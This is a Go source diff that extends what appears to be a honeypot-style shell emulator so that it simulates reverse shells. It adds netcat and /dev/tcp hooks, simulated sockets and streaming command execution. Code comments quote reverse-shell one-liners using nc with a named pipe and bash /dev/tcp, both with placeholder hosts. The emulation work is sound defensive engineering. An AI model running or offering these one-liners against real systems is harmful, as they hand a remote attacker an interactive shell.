@@ -6,11 +6,13 @@
 package shell
 
 import (
+	"bufio"
 	"bytes"
 	"context"
 	"errors"
 	"fmt"
 	"io"
+	"io/fs"
 	"log/slog"
 	"maps"
 	"path"
@@ -101,6 +103,36 @@ func (p *Proc) Terminal() bool {
 	return p.Sh.TTY != nil && p.Stdout == p.Sh.Stdout
 }
 
+// Subshell returns a new shell process started by the program, reading
+// stdin and writing stdout and stderr, as nc -e starts one. Commands run
+// in it keep their state, such as the directory, between calls.
+func (p *Proc) Subshell(stdin io.Reader, stdout, stderr io.Writer) *Shell {
+	c := p.Sh.sub(true)
+	c.Stdin, c.Stdout, c.Stderr = stdin, stdout, stderr
+	c.interactive = false
+	return c
+}
+
+// StdoutFIFO reports whether the program writes into a named pipe, as nc
+// does in the reverse shell `cat /tmp/f | sh -i 2>&1 | nc HOST PORT >/tmp/f`.
+func (p *Proc) StdoutFIFO() bool {
+	w, ok := p.Stdout.(*fileWriter)
+	if !ok {
+		return false
+	}
+	n, err := p.Sh.FS.Stat(w.path)
+	return err == nil && n.Mode&fs.ModeNamedPipe != 0
+}
+
+// Netcat runs the shell's Netcat hook, reporting false when there is none
+// or it does not simulate this command line.
+func (p *Proc) Netcat(ctx context.Context) (int, bool) {
+	if p.Sh.Netcat == nil {
+		return 0, false
+	}
+	return p.Sh.Netcat(ctx, p)
+}
+
 // Delegate runs the program with the shell's Unknown command.
 func (p *Proc) Delegate(ctx context.Context) int {
 	return p.Sh.Unknown(ctx, p)
@@ -141,18 +173,25 @@ type savedVar struct {
 
 // Shell is one shell process and the state it gives the programs it runs.
 type Shell struct {
-	FS             *vfs.FS
-	Stdin          io.Reader
-	Stdout         io.Writer
-	Stderr         io.Writer
-	TTY            TTY       // nil unless the shell is interactive
-	Login          time.Time // when the session began, as utmp records the login
-	ttyOut         io.Writer // unwrapped terminal stdout saved by RunInteractive
-	ttyErr         io.Writer // unwrapped terminal stderr saved by RunInteractive
-	Cmds           map[string]Command
-	Unknown        Command // runs programs with no native implementation
-	ExecDelay      func(ctx context.Context, resolvedPath string)
-	OnUnsupported  func(kind, detail string)
+	FS            *vfs.FS
+	Stdin         io.Reader
+	Stdout        io.Writer
+	Stderr        io.Writer
+	TTY           TTY       // nil unless the shell is interactive
+	Login         time.Time // when the session began, as utmp records the login
+	ttyOut        io.Writer // unwrapped terminal stdout saved by RunInteractive
+	ttyErr        io.Writer // unwrapped terminal stderr saved by RunInteractive
+	Cmds          map[string]Command
+	Unknown       Command // runs programs with no native implementation
+	ExecDelay     func(ctx context.Context, resolvedPath string)
+	OnUnsupported func(kind, detail string)
+	// Netcat, if set, simulates an nc command line, reporting false for
+	// one it leaves to the program's own handler.
+	Netcat func(ctx context.Context, p *Proc) (int, bool)
+	// OpenTCP, if set, connects a bash /dev/tcp/HOST/PORT redirection,
+	// reporting why it failed in strerror(3) wording.
+	OpenTCP        func(ctx context.Context, fsys *vfs.FS, host, port string) (io.ReadWriteCloser, error)
+	sockets        map[int]*socket // descriptors exec opened, closed when the command line ends
 	OnCommandStart func(cmd string)
 	OnCommand      func(cmd, output string, exitCode int)
 	Bash           BashInfo            // the GNU bash build; a known version also enables prompt escape decoding
@@ -321,6 +360,7 @@ func (s *Shell) sub(process bool) *Shell {
 	c.readonly = maps.Clone(s.readonly)
 	c.opts = maps.Clone(s.opts)
 	c.Params = slices.Clone(s.Params)
+	c.sockets = maps.Clone(s.sockets)
 	c.localScopes = nil
 	c.steps, c.brk, c.cont, c.ret, c.Exited = 0, 0, 0, false, false
 	c.flushCommand = nil
@@ -393,6 +433,49 @@ func Incomplete(src string) bool {
 func (s *Shell) Run(ctx context.Context, src string) {
 	s.steps = 0
 	s.eval(ctx, src, fds{in: s.Stdin, out: s.Stdout, err: s.Stderr})
+	s.closeSockets(nil)
+}
+
+// closeSockets closes the descriptors exec opened, except those the parent
+// shell, whose own they are, passed down in inherited.
+func (s *Shell) closeSockets(inherited map[int]*socket) {
+	for fd, sk := range s.sockets {
+		if inherited[fd] != sk {
+			_ = sk.Close() //nolint:errcheck // nothing to report on a simulated socket
+		}
+	}
+	s.sockets = nil
+}
+
+// RunStream runs the commands read from r as they arrive, one complete
+// command at a time, as a shell reading a pipe or socket does: a server
+// driving a reverse shell sees each command's output before it sends the
+// next. With prompt set, the shell is interactive and prompts on stderr.
+func (s *Shell) RunStream(ctx context.Context, r io.Reader, prompt func(*Shell) string) int {
+	br := bufio.NewReaderSize(r, 64<<10)
+	var pending strings.Builder
+	for !s.Exited && ctx.Err() == nil {
+		if prompt != nil && pending.Len() == 0 {
+			printf(s.Stderr, "%s", s.expandPrompt(prompt(s)))
+		}
+		line, err := br.ReadString('\n')
+		pending.WriteString(line)
+		if err == nil && Incomplete(pending.String()) {
+			continue
+		}
+		if src := pending.String(); strings.TrimSpace(src) != "" {
+			// Commands read no further input: it is the shell's script.
+			s.eval(ctx, src, fds{in: strings.NewReader(""), out: s.Stdout, err: s.Stderr})
+		}
+		pending.Reset()
+		if err != nil {
+			if prompt != nil && s.Dialect == DialectBash {
+				printf(s.Stderr, "exit\n")
+			}
+			break
+		}
+	}
+	return s.Status
 }
 
 // RunCommand runs a non-interactive command string (such as `ssh host 'cmd'`)
@@ -568,8 +651,46 @@ func (s *Shell) eval(ctx context.Context, src string, f fds) {
 }
 
 // parse parses src as a bash script (which also covers ksh93 / POSIX syntax).
+// Like bash, it reads a "((" that does not form an arithmetic command, as in
+// "((X=f; [ -f $X ]) || ((curl ...)))", as two subshells.
 func parse(src string) (*syntax.File, error) {
+	f, err := parseBash(src)
+	retry := src
+	for range 8 {
+		if err == nil {
+			return f, nil
+		}
+		i := nestedSubshell(retry, err)
+		if i < 0 {
+			break
+		}
+		retry = retry[:i+1] + " " + retry[i+1:]
+		var rerr error
+		if f, rerr = parseBash(retry); rerr == nil {
+			return f, nil
+		}
+		err = rerr
+	}
+	return parseBash(src) // the error, as the source has it
+}
+
+func parseBash(src string) (*syntax.File, error) {
 	return syntax.NewParser(syntax.Variant(syntax.LangBash)).Parse(strings.NewReader(src), "")
+}
+
+// nestedSubshell returns the offset of the "((" a parse error falls in or
+// after, if it opens a command and not a $(( )) expansion, or -1.
+func nestedSubshell(src string, err error) int {
+	end := len(src)
+	if e, ok := errors.AsType[syntax.ParseError](err); ok && !e.Incomplete {
+		end = min(int(e.Pos.Offset())+2, len(src))
+	}
+	for i := strings.LastIndex(src[:end], "(("); i >= 0; i = strings.LastIndex(src[:i], "((") {
+		if i == 0 || src[i-1] != '$' {
+			return i
+		}
+	}
+	return -1
 }
 
 // syntaxError reports err in bash or ksh93 wording.
@@ -766,8 +887,9 @@ func (s *Shell) stmt(ctx context.Context, st *syntax.Stmt, f fds) {
 		f.in = strings.NewReader("")
 	}
 
-	f, files, err := s.redirect(ctx, st.Redirs, f)
+	f, op, err := s.redirect(ctx, st.Redirs, f)
 	if err != nil {
+		op.closeSockets(nil)
 		s.errorf(f.err, "%v", err)
 		s.Status = 1
 		if s.Dialect == DialectDash || s.Dialect == DialectAsh {
@@ -776,7 +898,20 @@ func (s *Shell) stmt(ctx context.Context, st *syntax.Stmt, f fds) {
 		return
 	}
 	status := s.cmd(ctx, st.Cmd, f)
-	for _, w := range files {
+	if c, ok := st.Cmd.(*syntax.CallExpr); ok && len(c.Args) == 1 && c.Args[0].Lit() == "exec" {
+		// exec without a command opens its redirections in the shell.
+		for fd, sk := range op.fds {
+			if old := s.sockets[fd]; old != nil && old != sk {
+				_ = old.Close() //nolint:errcheck // nothing to report on a simulated socket
+			}
+			if s.sockets == nil {
+				s.sockets = make(map[int]*socket)
+			}
+			s.sockets[fd] = sk
+		}
+	}
+	op.closeSockets(s.sockets)
+	for _, w := range op.files {
 		if err := w.close(); err != nil {
 			s.errorf(f.err, "%v", s.redirCreateError(w.name, err))
 			status = 1
@@ -1638,8 +1773,11 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect) int {
 	child.Params = []string{proc.Args[0]} // as invoked: sh, or /bin/sh
 	child.lineBase, child.lineno, child.interactive, child.cmdString = 0, 0, false, false
 	child.SetBash(proc.Sh.Bash, proc.Sh.programPath(proc.Args[0]))
+	defer child.closeSockets(proc.Sh.sockets)
 
 	args := proc.Args[1:]
+	interactive := false // -i
+	stdinScript := false // -s: the script is stdin, and the operands its arguments
 	for len(args) > 0 && strings.HasPrefix(args[0], "-") && args[0] != "-c" {
 		if args[0] == "--" {
 			args = args[1:]
@@ -1649,7 +1787,32 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect) int {
 			printf(proc.Stdout, "%s", child.Bash.versionText())
 			return 0
 		}
+		if !strings.HasPrefix(args[0], "--") {
+			interactive = interactive || strings.ContainsRune(args[0], 'i')
+			stdinScript = stdinScript || strings.ContainsRune(args[0], 's')
+		}
 		args = args[1:]
+	}
+	if stdinScript {
+		child.Params = append(child.Params, args...)
+	}
+	childPrompt := func(cur *Shell) string {
+		if v := cur.Vars["PS1"]; v != "" {
+			return v
+		}
+		if cur.posixMode() {
+			return `\s-\v\$ ` // bash as sh reads no rc file, so keeps its default
+		}
+		if dialect == DialectBash {
+			if proc.Sh.promptFn != nil {
+				return proc.Sh.promptFn(cur)
+			}
+			return `\s-\v\$ `
+		}
+		if cur.FS != nil && cur.FS.User == "root" {
+			return "# "
+		}
+		return "$ "
 	}
 	var src string
 	switch {
@@ -1663,7 +1826,7 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect) int {
 			child.Params = slices.Clone(args[2:])
 		}
 		child.startCmdString()
-	case len(args) > 0:
+	case len(args) > 0 && !stdinScript:
 		data, err := child.FS.ReadFile(proc.Abs(args[0]))
 		if err != nil {
 			if dialect == DialectBash {
@@ -1686,22 +1849,25 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect) int {
 		if proc.Sh.ttyErr != nil {
 			child.Stderr = proc.Sh.ttyErr
 		}
-		childPrompt := func(cur *Shell) string {
-			if v := cur.Vars["PS1"]; v != "" {
-				return v
-			}
-			if cur.posixMode() {
-				return `\s-\v\$ ` // bash as sh reads no rc file, so keeps its default
-			}
-			if dialect == DialectBash && proc.Sh.promptFn != nil {
-				return proc.Sh.promptFn(cur)
-			}
-			if cur.FS != nil && cur.FS.User == "root" {
-				return "# "
-			}
-			return "$ "
-		}
 		return child.RunInteractive(ctx, nil, childPrompt)
+	case isSocket(proc.Stdin):
+		// A reverse shell, such as bash -i >& /dev/tcp/HOST/PORT 0>&1.
+		var prompt func(*Shell) string
+		if interactive {
+			switch dialect {
+			case DialectBash:
+				printf(child.Stderr, "%s: cannot set terminal process group (%d): Inappropriate ioctl for device\n%s: no job control in this shell\n",
+					child.Params[0], proc.Sh.PID, child.Params[0])
+			case DialectDash:
+				printf(child.Stderr, "%s: 0: can't access tty; job control turned off\n", child.Params[0])
+			default:
+			}
+			prompt = childPrompt
+		}
+		child.steps = proc.Sh.steps
+		child.RunStream(ctx, proc.Stdin, prompt)
+		proc.Sh.steps = child.steps
+		return child.Status
 	default:
 		data, err := io.ReadAll(io.LimitReader(proc.Stdin, vfs.MaxBytes))
 		if err != nil {
